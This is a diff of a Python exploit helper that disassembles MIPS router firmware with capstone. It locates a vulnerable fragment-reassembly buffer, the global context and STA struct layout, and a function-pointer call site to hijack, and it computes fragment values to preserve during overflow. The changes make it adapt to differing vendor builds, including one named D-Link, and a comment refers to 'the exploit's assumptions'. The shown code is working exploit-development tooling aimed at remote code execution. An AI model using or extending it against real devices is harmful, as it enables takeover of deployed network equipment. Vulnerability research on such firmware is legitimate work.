@@ -520,20 +520,20 @@ def find_hijack_callsite(elf, max_gap=14):
     return None, None
 
 
-def find_reassembly_fn(elf, buf_addiu_addrs):
+def find_reassembly_fn(elf, buf_sites):
     """
-    The vulnerable reassembly function contains the addiu building the
-    buffer base. Pick the addiu site whose enclosing function also reads
-    declared_len/total_len; return its function start (snapped forward to
-    the `addiu $sp, $sp, -N` prologue when the jr-based start lands on the
-    previous function's padding).
+    The vulnerable reassembly function contains the buffer-base accesses
+    (addiu/lw/sw with the reassembly_buf offset). Pick the site whose
+    enclosing function also reads declared_len/total_len; return its
+    function start (snapped forward to the `addiu $sp, $sp, -N` prologue
+    when the jr-based start lands on the previous function's padding).
     """
     words = dict(_iter_exec_words(elf))
-    for site in buf_addiu_addrs:
+    for site in buf_sites:
         fs = find_function_start(elf, site)
         if fs is None:
             continue
-        for j in range(8):
+        for j in range(0, 8):
             va = fs + 4 * j
             w = words.get(va)
             if w is None:
@@ -569,15 +569,17 @@ def compute_frag2_preserve(sta, buf, ctx_ptr_slot):
     return out
 
 
-def derive_ctx_slot_off(elf, struct_hits):
+def derive_ctx_slot_off(elf, gp):
     """
-    Derive the global-context slot offset (holding the STA pointer) and the
-    STA offset inside the context from the session-open function, located
-    via the memset-size constant (max struct offset + 8, e.g. 0x1054):
-        lw  $r1, D($gp)        <- context pointer
+    Derive the global-context layout per firmware, independent of build
+    constants. Scans for the session-open store shape:
+        lw    $r1, D($gp)      <- context pointer P
         addiu $r2, $r1, K      <- STA = P + K
-        sw  $r2, X($r1)        <- *(P + X) = STA
-    Returns (ctx_slot_disp, sta_offset_k) or (None, None).
+        sw    $r2, X($r1)      <- *(P + X) = STA
+    Candidates are filtered by requiring STA and the reassembly buffer
+    (STA + 0x814) to land inside the binary's writable segment (static BSS).
+    Returns list of dicts: {"ctx_disp": D, "store_off": X, "sta_k": K,
+    "ctx_ptr_value": .., "sta_base": .., "buffer_addr": ..}.
     """
     import capstone
     md = capstone.Cs(
@@ -586,51 +588,114 @@ def derive_ctx_slot_off(elf, struct_hits):
     md.detail = True
     MO = capstone.mips_const
 
-    memset_size = max(STRUCT_OFFSETS.values()) + 8
-    # find the addiu $6, $zero, memset_size site (a2 = size for memset)
-    site = None
+    rw = [(v, v + m) for t, _o, v, _f, m in elf.program_headers()
+          if t == PT_LOAD and m > 0]
+
+    def in_rw(a):
+        return any(lo <= a < hi for lo, hi in rw)
+
+    out = []
     for va, w in _iter_exec_words(elf):
-        if (w >> 26) == 0x09 and ((w >> 21) & 0x1F) == 0 \
-                and ((w >> 16) & 0x1F) == 6 and (w & 0xFFFF) == memset_size:
-            site = va
-            break
-    if site is None:
-        return None, None
-    fs = find_function_start(elf, site)
-    if fs is None:
-        return None, None
-    off = elf.vaddr_to_offset(fs)
-    if off is None:
-        return None, None
-    code = elf.data[off:off + (site - fs) + 0x60]
-    ins_list = list(md.disasm(code, fs))
-    # walk from the memset-size addiu forward
-    start = next((i for i, I in enumerate(ins_list)
-                  if I.address == site), 0)
-    ctx_disp, sta_k = None, 0
-    prev_gplw_reg = None
-    for I in ins_list[start + 1:]:
-        if I.mnemonic == "lw" and len(I.operands) == 2:
-            dst, mem = I.operands
-            if (mem.type == MO.MIPS_OP_MEM and
-                    mem.mem.base == MO.MIPS_REG_GP and
-                    ctx_disp is None):
-                ctx_disp = mem.mem.disp
-                prev_gplw_reg = dst.reg
-        elif (I.mnemonic in ("addiu", "addi") and len(I.operands) == 3 and
-                prev_gplw_reg is not None):
-            dst, src, imm = I.operands
-            if (src.type == MO.MIPS_OP_REG and src.reg == prev_gplw_reg and
-                    sta_k == 0):
-                k = imm & 0xFFFFFFFF
-                sta_k = k - 0x100000000 if k & 0x80000000 else k
-        elif I.mnemonic == "sw" and len(I.operands) == 2:
-            src, mem = I.operands
-            if (mem.type == MO.MIPS_OP_MEM and ctx_disp is not None and
-                    mem.mem.disp != ctx_disp and
-                    mem.mem.disp > 0x1000):
-                return ctx_disp, mem.mem.disp
-    return None, None
+        if w >> 26 != 0x2B:               # sw
+            continue
+        disp = w & 0xFFFF
+        if disp <= 0x800:                 # ctx slot must be deep in the ctx
+            continue
+        off = elf.vaddr_to_offset(va)
+        if off is None:
+            continue
+        code = elf.data[max(0, off - 0x40):off + 4]
+        ins_list = list(md.disasm(code, va - (len(code) & ~3) + 4))
+        if not ins_list or ins_list[-1].mnemonic != "sw":
+            continue
+        sw_ins = ins_list[-1]
+        if (len(sw_ins.operands) != 2 or
+                sw_ins.operands[1].type != MO.MIPS_OP_MEM):
+            continue
+        src = sw_ins.operands[0].reg
+        base = sw_ins.operands[1].mem.base
+        ctx_disp = sta_k = None
+        for I in reversed(ins_list[:-1]):
+            if len(I.operands) < 2:
+                continue
+            d0 = I.operands[0]
+            if d0.type != MO.MIPS_OP_REG or d0.reg not in (base, src):
+                continue
+            if I.mnemonic == "lw" and len(I.operands) == 2:
+                mem = I.operands[1]
+                if (mem.type == MO.MIPS_OP_MEM and
+                        mem.mem.base == MO.MIPS_REG_GP):
+                    ctx_disp = mem.mem.disp
+                    if d0.reg == src and sta_k is None:
+                        sta_k = 0
+                    break
+            if (I.mnemonic in ("addiu", "addi") and len(I.operands) == 3 and
+                    I.operands[1].type == MO.MIPS_OP_REG and
+                    d0.reg == src):
+                imm = I.operands[2].imm
+                sta_k = imm - 0x10000 if imm & 0x8000 else imm
+                src = I.operands[1].reg
+        if ctx_disp is None or sta_k is None or gp is None:
+            continue
+        # resolve P from the .data initializer at gp+ctx_disp
+        p_slot = (gp + ctx_disp) & 0xFFFFFFFF
+        p_off = elf.vaddr_to_offset(p_slot)
+        if p_off is None:
+            continue
+        p_val = struct.unpack_from(elf.end + "I", elf.data, p_off)[0]
+        if not p_val:
+            continue
+        sta = (p_val + sta_k) & 0xFFFFFFFF
+        buf = (sta + STRUCT_OFFSETS["reassembly_buf"]) & 0xFFFFFFFF
+        if not (in_rw(sta) and in_rw(buf)):
+            continue
+        # score: the real session-open site memsets the struct just before
+        # (addiu $6, $zero, SIZE with SIZE >= 0x400)
+        score = 1 if sta_k >= 0x400 else 0
+        for I in ins_list[:-1]:
+            if (I.mnemonic in ("addiu", "addi") and len(I.operands) == 3 and
+                    I.operands[1].type == MO.MIPS_OP_REG and
+                    I.operands[1].reg == MO.MIPS_REG_ZERO and
+                    I.operands[2].imm >= 0x400):
+                score += 2
+                break
+        key = (ctx_disp, disp, sta_k)
+        if any(o["ctx_disp"] == ctx_disp and o["store_off"] == disp
+               and o["sta_k"] == sta_k for o in out):
+            continue
+        out.append({"ctx_disp": ctx_disp, "store_off": disp,
+                    "sta_k": sta_k, "ctx_ptr_value": p_val,
+                    "sta_base": sta, "buffer_addr": buf, "score": score})
+    out.sort(key=lambda c: c["score"], reverse=True)
+    return out
+
+
+def _confirm_slot(elf, store_off, buf_sites, max_gap=10):
+    """
+    Count how many reassembly_buf access sites load their base pointer via
+    `lw $r, store_off($s)` within max_gap instructions before the access.
+    The true ctx slot feeds the struct-offset code; decoys do not.
+    """
+    import capstone
+    md = capstone.Cs(
+        capstone.CS_ARCH_MIPS, capstone.CS_MODE_MIPS32 +
+        (capstone.CS_MODE_BIG_ENDIAN if not elf.little else 0))
+    md.detail = True
+    MO = capstone.mips_const
+    hits = 0
+    for site in buf_sites:
+        off = elf.vaddr_to_offset(site)
+        if off is None:
+            continue
+        code = elf.data[max(0, off - 0x30):off + 4]
+        ins_list = list(md.disasm(code, site - (len(code) & ~3) + 4))
+        for I in reversed(ins_list[:-1]):
+            if (I.mnemonic == "lw" and len(I.operands) == 2 and
+                    I.operands[1].type == MO.MIPS_OP_MEM and
+                    I.operands[1].mem.disp == store_off):
+                hits += 1
+                break
+    return hits
 
 
 def static_analysis(elf):
@@ -645,34 +710,45 @@ def static_analysis(elf):
         k: len(v) for k, v in offset_hits.items()
     }
     core = [k for k in STRUCT_OFFSETS if k in offset_hits]
-    result["layout_verified"] = sorted(core) == sorted(STRUCT_OFFSETS)
+    # honest verification: all offsets present AND the hijack func ptr is
+    # actually LOADED somewhere (lw) - stores/addiu alone do not prove the
+    # struct layout matches the exploit's assumptions
+    func_lw = any(h["op"] == "lw"
+                  for h in offset_hits.get("rce_func", []))
+    result["layout_verified"] = (sorted(core) == sorted(STRUCT_OFFSETS)
+                                 and func_lw)
 
-    # derive the ctx-slot offset per firmware (0x2ef4 is SDK-typical but
-    # some builds relocate the global context layout)
-    ctx_disp, store_off = derive_ctx_slot_off(elf, offset_hits)
-    result["ctx_slot_disp"] = ctx_disp
-    result["ctx_sta_store_off"] = store_off
-    slot_off = store_off if store_off is not None else CTX_STA_SLOT_OFF
-
-    sta_sites = [a for a, _w in find_sta_ptr_store(elf, slot_off)]
-    result["sta_ptr_store_sites"] = sta_sites
-
-    chain = None
-    for va in sta_sites:
-        chain = resolve_sta_chain(elf, gp, va)
-        if chain:
-            break
+    # derive the ctx layout per firmware (0x2ef4/0x1ea0 are SDK-typical but
+    # other builds relocate the global context - e.g. D-Link 0xfb0/0x780)
+    cands = derive_ctx_slot_off(elf, gp)
+    result["ctx_layout_candidates"] = [
+        {k: (hex(v) if isinstance(v, int) else v) for k, v in c.items()}
+        for c in cands]
+    # cross-confirm: the true slot is the one the struct-offset code loads
+    # (lw $r, store_off($s) shortly before the reassembly_buf accesses)
+    buf_sites = [h["addr"] for h in offset_hits.get(
+        "reassembly_buf", [])]
+    for c in cands:
+        c["confirm"] = _confirm_slot(elf, c["store_off"], buf_sites)
+    cands.sort(key=lambda c: (c.get("confirm", 0), c.get("score", 0)),
+               reverse=True)
+    chain = cands[0] if cands else None
+    if chain is None:
+        # fallback: SDK-typical slot, then the older per-site resolver
+        sta_sites = [a for a, _w in find_sta_ptr_store(elf)]
+        result["sta_ptr_store_sites"] = sta_sites
+        for va in sta_sites:
+            chain = resolve_sta_chain(elf, gp, va)
+            if chain:
+                break
     if chain:
         result.update(chain)
         buf = (chain["sta_base"] + STRUCT_OFFSETS["reassembly_buf"]) & 0xFFFFFFFF
         result["buffer_addr"] = buf
-        # consistency: STA struct end should touch the ctx slot
-        result["ctx_slot_consistent"] = (
-            (chain["ctx_ptr_value"] + CTX_STA_SLOT_OFF) ==
-            (chain["sta_base"] + 0x1054))
+        result["ctx_sta_store_off"] = store_off_of(chain)
 
         addiu_buf = [h["addr"] for h in offset_hits.get(
-            "reassembly_buf", []) if h["op"] == "addiu"]
+            "reassembly_buf", [])]
         fn, site = find_reassembly_fn(elf, addiu_buf)
         result["reassembly_fn"] = fn
         result["buf_addiu_site"] = site
@@ -680,8 +756,13 @@ def static_analysis(elf):
         result["hijack_lw_site"] = lw_addr
         result["hijack_jalr"] = jalr_addr
         result["frag2_preserve"] = compute_frag2_preserve(
-            chain["sta_base"], buf, chain["ctx_ptr_value"] + CTX_STA_SLOT_OFF)
+            chain["sta_base"], buf, chain["ctx_ptr_value"] + store_off_of(chain))
     return result
+
+
+def store_off_of(chain):
+    """Store offset from either derivation shape."""
+    return chain.get("store_off", CTX_STA_SLOT_OFF)
 
 
 # ======================================================================
@@ -826,7 +907,9 @@ def main():
             sa = static
             print(f"    [static] _gp          : {sa['gp']:#x} ({sa['gp_evidence']} prologues)")
             print(f"    [static] ctx P        : {sa['ctx_ptr_value']:#x} "
-                  f"(slot {sa['ctx_ptr_slot']:#x}, +{sa['sta_offset_in_ctx']:#x})")
+                  f"(slot disp {sa.get('ctx_disp', 0):#x}, "
+                  f"store off {sa.get('ctx_sta_store_off', 0):#x}, "
+                  f"+{sa.get('sta_k', sa.get('sta_offset_in_ctx', 0)):#x})")
             print(f"    [static] STA base     : {sa['sta_base']:#x}")
             print(f"    [static] buffer       : {sa['buffer_addr']:#x} "
                   f"(layout_verified={sa['layout_verified']})")
